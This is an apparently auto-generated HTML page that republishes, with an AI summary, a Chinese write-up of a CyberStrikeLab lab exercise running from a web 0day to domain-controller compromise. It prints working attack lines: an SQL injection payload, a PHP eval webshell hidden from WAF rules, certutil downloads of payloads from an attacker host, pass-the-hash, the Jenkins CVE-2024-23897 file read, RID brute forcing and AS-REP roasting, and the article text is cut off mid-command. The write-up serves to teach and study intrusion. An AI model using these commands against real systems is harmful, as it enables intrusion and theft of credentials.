@@ -1,0 +1,323 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>CyberStrikeLab-Medal：从 0day 审计到域控权限的全链路渗透复盘 - 安全知识库</title>
+    <style>
+        :root {
+            --primary: #2196f3;
+            --primary-dark: #1976d2;
+            --accent: #00bcd4;
+            --bg: #f5f7fa;
+            --card-bg: #ffffff;
+            --text: #333;
+            --text-light: #666;
+            --border: #e0e0e0;
+            --tag-bg: #e3f2fd;
+            --tag-text: #1565c0;
+            --danger: #f44336;
+        }
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, "Helvetica Neue", Arial, "PingFang SC", "Microsoft YaHei", sans-serif;
+            background: var(--bg);
+            color: var(--text);
+            line-height: 1.6;
+        }
+        /* 顶部横幅 */
+        .hero {
+            background: linear-gradient(135deg, var(--primary), var(--accent));
+            color: #fff;
+            padding: 60px 20px 40px;
+            text-align: center;
+            box-shadow: 0 4px 20px rgba(0,0,0,.15);
+        }
+        .hero h1 { font-size: 2.4em; margin-bottom: 10px; }
+        .hero p { font-size: 1.1em; opacity: .9; }
+        .hero .stats { margin-top: 20px; display: flex; justify-content: center; gap: 30px; flex-wrap: wrap; }
+        .hero .stat { text-align: center; }
+        .hero .stat .num { font-size: 2em; font-weight: 700; }
+        .hero .stat .label { font-size: .85em; opacity: .85; }
+        /* 导航/筛选 */
+        .toolbar {
+            background: var(--card-bg);
+            padding: 15px 20px;
+            border-bottom: 1px solid var(--border);
+            position: sticky; top: 0; z-index: 100;
+            box-shadow: 0 2px 8px rgba(0,0,0,.06);
+        }
+        .toolbar-inner {
+            max-width: 1200px; margin: 0 auto;
+            display: flex; gap: 12px; align-items: center; flex-wrap: wrap;
+        }
+        .toolbar input[type="text"] {
+            flex: 1; min-width: 200px;
+            padding: 8px 14px; border: 1px solid var(--border);
+            border-radius: 20px; font-size: .95em; outline: none;
+        }
+        .toolbar input[type="text"]:focus { border-color: var(--primary); }
+        .toolbar select {
+            padding: 8px 12px; border: 1px solid var(--border);
+            border-radius: 20px; background: #fff; cursor: pointer; font-size: .9em;
+        }
+        /* 标签云 */
+        .tag-cloud {
+            max-width: 1200px; margin: 20px auto; padding: 0 20px;
+            display: flex; gap: 10px; flex-wrap: wrap; justify-content: center;
+        }
+        .tag-cloud a {
+            padding: 5px 14px; background: var(--tag-bg); color: var(--tag-text);
+            border-radius: 15px; text-decoration: none; font-size: .85em;
+            transition: .2s;
+        }
+        .tag-cloud a:hover { background: var(--primary); color: #fff; }
+        .tag-cloud a .count { opacity: .6; font-size: .85em; }
+        /* 文章列表 */
+        .container { max-width: 1200px; margin: 0 auto; padding: 20px; }
+        .article-grid {
+            display: grid; grid-template-columns: repeat(auto-fill, minmax(340px, 1fr));
+            gap: 20px;
+        }
+        .card {
+            background: var(--card-bg); border-radius: 12px; overflow: hidden;
+            box-shadow: 0 2px 12px rgba(0,0,0,.08); transition: .25s;
+            display: flex; flex-direction: column;
+        }
+        .card:hover { transform: translateY(-4px); box-shadow: 0 8px 24px rgba(0,0,0,.12); }
+        .card-banner { width: 100%; height: 170px; object-fit: cover; background: linear-gradient(135deg,#eceff1,#cfd8dc); }
+        .card-body { padding: 16px 18px; flex: 1; display: flex; flex-direction: column; }
+        .card-meta { font-size: .8em; color: var(--text-light); margin-bottom: 8px; }
+        .card-meta .site-badge {
+            display: inline-block; padding: 2px 8px; border-radius: 10px;
+            background: var(--tag-bg); color: var(--tag-text); margin-right: 8px; font-weight: 600;
+        }
+        .card-title { font-size: 1.05em; font-weight: 600; margin-bottom: 8px; line-height: 1.4; }
+        .card-title a { color: var(--text); text-decoration: none; }
+        .card-title a:hover { color: var(--primary); }
+        .card-summary { font-size: .88em; color: var(--text-light); flex: 1; }
+        .card-tags { margin-top: 10px; display: flex; gap: 6px; flex-wrap: wrap; }
+        .card-tag {
+            padding: 2px 10px; border-radius: 12px; font-size: .75em;
+            background: var(--tag-bg); color: var(--tag-text);
+        }
+        .card-tag.unmatched { background: #fff3e0; color: #e65100; }
+        .card-footer { margin-top: 12px; display: flex; justify-content: space-between; align-items: center; }
+        .card-footer a.read { color: var(--primary); text-decoration: none; font-size: .85em; font-weight: 600; }
+        .card-footer a.read:hover { text-decoration: underline; }
+        /* 单文章详情 */
+        .detail { max-width: 860px; margin: 0 auto; padding: 30px 20px 60px; }
+        .detail h1 { margin-bottom: 12px; line-height: 1.3; }
+        .detail .meta { color: var(--text-light); margin-bottom: 24px; font-size: .9em; }
+        .detail .analysis {
+            background: var(--card-bg); border-radius: 12px; padding: 24px 28px;
+            box-shadow: 0 2px 12px rgba(0,0,0,.06); white-space: pre-wrap;
+            line-height: 1.8; font-size: .95em;
+        }
+        .detail .section-title { margin: 20px 0 10px; font-size: 1.1em; color: var(--primary-dark); }
+        .back-link { color: var(--primary); text-decoration: none; margin-bottom: 20px; display: inline-block; }
+        .back-link:hover { text-decoration: underline; }
+        .empty { text-align: center; padding: 60px 20px; color: var(--text-light); }
+        footer { text-align: center; padding: 30px; color: var(--text-light); font-size: .85em; }
+        @media (max-width: 600px) {
+            .hero h1 { font-size: 1.6em; }
+            .article-grid { grid-template-columns: 1fr; }
+        }
+    </style>
+</head>
+<body>
+    <div class="hero">
+        <h1>📡 安全知识库</h1>
+        <p>技术博客文章 AI 分析与可视化收集</p>
+    </div>
+<div class="detail">
+    <a class="back-link" href="../index.html">← 返回列表</a>
+    <h1>CyberStrikeLab-Medal：从 0day 审计到域控权限的全链路渗透复盘</h1>
+    <div class="meta">
+        <span class="site-badge" style="display:inline-block;padding:2px 8px;border-radius:10px;background:#e3f2fd;color:#1565c0;font-weight:600;">xz</span>
+        发布日期：2026-03-16
+ · 作者：luther · <a href="https://xz.aliyun.com/news/91768" target="_blank" rel="noopener" style="color:#2196f3;">查看原文 ↗</a>    </div>
+
+    <div style="margin-bottom:16px;">
+        <strong>原始标签：</strong>
+        <span style="padding:2px 8px;background:#f5f5f5;border-radius:8px;font-size:.8em;margin:2px;">企业安全</span>
+    </div>
+
+    <div style="margin-bottom:20px;">
+        <strong>AI 匹配标签：</strong>
+        <div class="tag-group" style="margin-top:8px;">
+            <span class="card-tag" style="display:inline-block;padding:4px 12px;border-radius:12px;font-size:.9em;background:#e3f2fd;color:#1565c0;">主机安全</span>：LotL攻击、防御规避、横向移动、权限提升        </div>
+    </div>
+
+    <h2 class="section-title">📋 AI 分析报告</h2>
+    <div class="analysis">攻击事件背景：本文为 CyberStrikeLab 攻防实验室的靶场实战复盘，完整记录了一条从外部 Web 边界突破到域控沦陷的红队攻击链，沿途夺取 4 个 Flag。虽为演练环境，但其攻击路径与 TTP 与真实攻击者高度一致，属于典型的内网全链路渗透技术分享，与标签库主机安全类中的横向移动、权限提升、防御规避及 LotL 攻击主题高度契合。
+
+时间线：
+1. 初始访问（Flag 1）：目录扫描获取目标 Web 系统源码包，审计 install 模块发现重装锁定校验缺失的 0day，编写 Python 脚本强行重置后台管理员；
+2. 后台利用：在数据库执行模块发现可运行原始 SQL，使用 extractvalue 报错注入回显 user() 等信息，并探测 MySQL 写文件权限；
+3. 日志写 Shell：因 into outfile 受限，开启 general_log 并将日志路径改为 C:/phpStudy/WWW/a.php，执行含 PHP 木马语句的 SQL 落地 Webshell；
+4. 防御规避与上线：使用 end($_GET) 变形 Webshell 绕过 WAF 与杀软特征，经 certutil.exe 下载免杀载荷（哥斯拉/CS）上线，抓取本机 NTLM Hash 后以 wmiexec 哈希传递登录 172.50.66.15；
+5. 内网横向（Flag 2）：CS 内网探测发现同网段 Jenkins 服务器 172.50.66.42，利用 CVE-2024-23897 任意文件读取获取 Flag，再经 Groovy 脚本控制台执行命令上线 CS；
+6. 权限提升：Jenkins 以服务权限运行，使用烂土豆/Juicy Potato 通过 BITS 令牌模拟提权至 SYSTEM，抓取管理员 NTLM Hash，发现域 cyberstrikelab.com；
+7. 跨网段凭据复用（Flag 3）：以 guest 空口令对 10.0.0.66 进行 RID 爆破枚举用户结构，搜集到密码 cs1ab@aeun，本地认证验证后经 evil-winrm 登录获取 Flag，并在配置文件中发现 cslab 密码 cs1ab@aq；
+8. 域控绝杀（Flag 4）：枚举发现域用户 zhangsan 开启了不需要 Kerberos 预身份验证的配置，实施 AS-REP Roasting 获取其 Kerberos 哈希，hashcat 离线爆破出弱口令 Admin@123，登录后发现为高权限用户，导出全域 Hash，最终以管理员哈希经 evil-winrm 登录域控 10.0.0.3 夺取 Flag 4。
+
+攻击原理：
+- 0day 重装漏洞：安装逻辑未校验系统已完成安装的状态，可重复执行安装流程重置管理员凭据；
+- SQL 报错注入：extractvalue 拼接 concat 构造 XPath 报错以回显数据库信息；
+- MySQL 日志写 Shell：SET GLOBAL general_log_file 将日志重定向至 Web 目录，把含 PHP 代码的 SQL 语句写入 .php 文件实现 Getshell；
+- WAF 绕过：end($_GET) 取 URL 最后一个参数的值作为待执行代码，规避 $_POST[&#39;x&#39;] 类常见 Webshell 特征查杀；
+- CVE-2024-23897：Jenkins CLI 对 @ 字符进行文件路径展开，导致任意文件读取；
+- Juicy Potato：诱使高权限 BITS 服务发起 NTLM 认证并模拟其令牌，获得 SYSTEM 权限；
+- RID 爆破：以低权限 guest 账户遍历 RID，枚举目标机器用户结构与敏感用户组；
+- AS-REP Roasting：对关闭 Kerberos 预认证的域用户，KDC 直接返回以该用户密码 Hash 加密的 AS-REP 数据，可离线爆破还原明文；
+- 哈希传递（PtH）：wmiexec 与 evil-winrm 直接使用 NTLM Hash 完成远程认证，无需明文密码。
+
+攻击详情：攻击目标覆盖 Web 服务器 172.50.66.15、Jenkins 服务器 172.50.66.42、域成员主机 10.0.0.66 与域控 10.0.0.3（域 cyberstrikelab.com）；使用工具包括自研 Python 脚本、哥斯拉、CobaltStrike、certutil、wmiexec、nxc(NetExec)、evil-winrm、hashcat 等；凭据利用链条包括管理员 NTLM Hash、cs1ab@aeun、cs1ab@aq、zhangsan/Admin@123 及域控管理员哈希，充分体现凭据复用与哈希传递在内网渗透中的核心作用。
+
+攻击特征：
+- 典型从外到内的全链路攻击：源码审计 0day 突破边界 → Webshell 落地 → 内网横向 → 域凭据搜集 → 域控沦陷，攻击路径与 APT 式攻击高度相似；
+- 横向移动特征显著：跨网段凭据复用、Jenkins 服务利用、RID 爆破用户枚举、哈希传递远程执行贯穿多个攻击阶段；
+- 权限提升路径清晰：从 Web 服务权限经 Juicy Potato 提权至 SYSTEM，再借高权限域用户直达域控；
+- LotL 特征明显：多次利用系统自带 certutil.exe 下载载荷并以 -urlcache 参数清理缓存降低溯源风险，横向移动采用 WMI 方式（wmiexec），防御建议亦明确要求监控 certutil 等系统工具的异常调用；
+- 防御规避贯穿全程：Webshell 语法变形（end($_GET)）、免杀载荷切换、缓存痕迹清理；
+- 防御加固建议：删除 Web 安装目录、禁用域用户的不需要 Kerberos 预身份验证选项、内网全量部署 EDR 并开启系统工具异常调用监控。</div>
+    <p style="margin-top:10px;color:#999;font-size:.8em;">分析时间：2026-12-19T22:48:11</p>
+
+    <h2 class="section-title">📄 文章正文</h2>
+    <div class="analysis" style="white-space:pre-wrap;">CyberStrikeLab-Medal：从 0day 审计到域控权限的全链路渗透复盘
+0x00 拓扑
+0x01 初始访问：源码审计与 Web 边界突破 (Flag 1)
+渗透的第一步往往是资产识别。在对目标 Web 系统进行目录扫描时，我们获取到了其配套的源码包。
+1. 源码审计发现 0day
+通过对安装逻辑（
+install
+模块）的审计，发现开发者在处理安装步骤时，未对已经安装完成的系统进行严谨的“重装锁定”检查。
+实战操作：
+利用 Python 编写自动化脚本，强行重置后台管理员。
+2. 后台 SQL 注入与文件权限探测
+进入后台后，在“数据库执行”模块发现可以直接运行原始 SQL。为了进一步获取系统权限，我们需要确认 MySQL 是否具备写文件权限。
+报错注入获取信息
+：使用
+extractvalue
+快速回显数据。
+POST
+载荷：
+__token__=xxxx&amp;sql=/**/select 1 and (extractvalue(1,concat(0x7e,user(),0x7e)));#
+3. 日志注入 Getshell 与免杀绕过
+由于无法直接通过
+into outfile
+写入（可能存在路径限制或权限不足），我们选择
+日志写 Shell
+。
+开启全局日志
+：
+SET GLOBAL general_log = &#39;ON&#39;;
+更改日志路径
+：
+SET GLOBAL general_log_file = &#39;C:/phpStudy/WWW/a.php&#39;;
+写入木马
+：执行
+SELECT &#39;&lt;?php @eval(end($_GET));?&gt;&#39;;
+在管理员添加那里写入含有webshell语句的sql日志
+避坑指南（关键）
+：
+WAF 绕过
+：普通的
+$_POST[&#39;x&#39;]
+极易被杀软拦截。这里使用
+end($_GET)
+，意味着木马会取 URL 中最后一个参数的值作为代码执行，具有很强的隐蔽性。
+免杀上线
+：机器有自带的杀毒。我们需要下载更稳定的免杀 Webshell（如 Godzilla）或 CS 载荷。
+Certutil 技巧
+：利用
+certutil.exe -urlcache -split -f http://ip/okok.php okok.php
+进行文件落地。
+-urlcache
+参数能有效清理缓存记录，减小被溯源风险。
+http://172.50.66.15/a.php?a=system(&#34;certutil.exe -urlcache -split -f http://172.16.233.2:8848/okok.php okok.php&#34;);
+上线哥斯拉
+上线cs后抓取一下本机的hash
+使用wmiexec连接
+python3 wmiexec.py -hashes aad3b435b51404eeaad3b435b51404ee:5924d91918dabd39c976eb8620d54f9f 
+Administrator@172.50.66.15
+登录后继续信息收集，同网段发现其他主机172.50.66.42
+0x02 内网横向：Jenkins 漏洞与提权 (Flag 2)
+获取第一台机器权限后，通过 CS 内网发现同网段的 Jenkins 服务器（172.50.66.42）。
+1. Jenkins CLI 任意文件读取 (CVE-2024-23897)
+该版本的 Jenkins CLI 允许通过
+@
+字符读取服务器上的任意文件。
+下载工具
+：
+wget http://172.50.66.42:8080/jnlpJars/jenkins-cli.jar
+读取 Flag
+：
+java -jar jenkins-cli.jar -s http://172.50.66.42:8080 -http help 1 &#34;@c:\\flag.txt&#34;
+2. 权限提升：从服务权限到 SYSTEM
+通过 Jenkins 的脚本控制台（Groovy Script）执行命令上线 CS。由于 Jenkins 通常以服务权限运行，我们需要提权：
+利用手段
+：
+烂土豆（Rotten Potato / Juicy Potato）
+。
+原理
+：利用 BITS 服务模拟
+NT AUTHORITY\SYSTEM
+令牌。
+操作
+：在 CS 中运行提权插件，成功抓取到管理员 NTLM Hash。
+上线cs
+println &#34;certutil.exe -urlcache -split -f http://172.16.233.2:8848/cslab.exe cslab.exe&#34;.execute().text
+抓取hash,获取flag,发现域cyberstrikelab.com
+0x03 身份搜寻：跨网段的凭据复用 (Flag 3)
+此时我们已经进入了域环境的前奏。利用已获取的密码和哈希，对
+10.0.0.66
+进行渗透。
+1. RID 爆破与用户枚举
+枚举用户发现有guest账户，在没有高权限域账号时，利用
+nxc
+(NetExec) 的 Guest 账户权限进行 RID 爆破，可以快速理清目标机器的用户结构。
+nxc smb 10.0.0.66 -u guest -p &#39;&#39; --rid-brute
+此举帮我们确认了
+Administrator
+用户的 SID 为 500，并锁定了几个敏感用户组。
+2. 凭据提取与 RDP 登录
+使用guest用户登录10.0.0.66的smb，我们搜集到了密码
+cs1ab@aeun
+。尝试对 10.0.0.66 进行本地认证：
+nxc smb 10.0.0.66 -u Administrator -p &#39;cs1ab@aeun&#39; --local-auth
+使用evil-winrm登录，获取到flag
+evil-winrm -u administrator -p cs1ab@aeun -i 10.0.0.66
+信息收集的过程中在配置文件发现cslab的密码cs1ab@aq,当然也可以爆破拿到密码
+0x04 终极目标：AS-REP Roasting 绝杀域控 (Flag 4)
+最终目标是域控 DC (10.0.0.3)。
+1. AS-REP Roasting 攻击原理
+在域环境中，如果某个用户设置了**“不需要 Kerberos 预身份验证”**，攻击者可以向 KDC 请求该用户的身份验证票据（AS-REP），而 KDC 会返回一段用该用户密码 Hash 加密的数据。我们可以离线爆破这段数据得到明文密码。
+实战步骤：
+发现目标
+：枚举域用户
+zhangsan
+存在此配置缺陷。
+请求哈希
+：使用 nxc 获取 Hash。
+离线爆破
+：利用
+hashcat
+配合常用弱口令字典，成功破译
+zhangsan
+的密码为
+Admin@123
+。
+使用cslab用户枚举一下域内用户，发现有一个zhangsan的域用户
+成功通过 AS-REP Roasting 拿到了域用户  zhangsan 的 Kerberos 哈希
+登录发现zhangsan是高权限
+导出全域 Hash
+使用evil登录获取flag
+evil-winrm -u Administrator -H 427f2bde38
+...(正文已截断，完整内容请查看原文)</div>
+</div>
+    <footer>
+        由知识收集程序自动生成 · 数据来源：xz    </footer>
+</body>
+</html>
